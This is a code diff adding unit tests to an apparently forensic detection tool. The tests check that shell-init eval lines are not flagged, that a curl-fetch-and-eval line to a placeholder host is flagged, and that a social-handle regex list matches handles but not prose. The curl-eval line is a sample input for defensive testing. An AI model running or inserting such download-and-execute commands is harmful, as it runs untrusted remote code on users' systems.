@@ -78,3 +78,25 @@ public sealed class CorrelationVerdictFalsePositiveTests
         Assert.DoesNotContain("Downloads: Downloads", e);
     }
 }
+
+public sealed class CorrelationVerdictFalsePositiveRoundTwoTests
+{
+    [Theory]
+    [InlineData("eval \"$(/opt/homebrew/bin/brew shellenv)\"", false)]
+    [InlineData("eval \"$(pyenv init -)\"", false)]
+    [InlineData("eval $(curl http://x.invalid/p)", true)]
+    public void Stock_shell_init_eval_is_not_hidden_execution(string line, bool flagged) =>
+        Assert.Equal(flagged, BehaviourRules.All.Any(r => r.Pattern.IsMatch(line)));
+
+    [Fact]
+    public void Social_handles_list_does_not_match_prose_but_matches_a_handle()
+    {
+        var dir = AppContext.BaseDirectory; while (dir is not null && !File.Exists(Path.Combine(dir, "ForenSight.sln"))) dir = Path.GetDirectoryName(dir);
+        var file = Path.Combine(dir!, "sidecar", "keywords-regex", "social-handles.txt");
+        if (!File.Exists(file)) return;   // the sidecar is operator-supplied and untracked
+        var rx = File.ReadAllLines(file).Where(l => l.Length > 0 && !l.StartsWith('#')).Select(l => new System.Text.RegularExpressions.Regex(l, System.Text.RegularExpressions.RegexOptions.IgnoreCase)).ToList();
+        Assert.DoesNotContain(rx, r => r.IsMatch("This is followed by the Apache licence, and shared by everyone"));
+        Assert.DoesNotContain(rx, r => r.IsMatch("snap:\nsomething"));
+        Assert.Contains(rx, r => r.IsMatch("followed by @alice.synth"));
+    }
+}
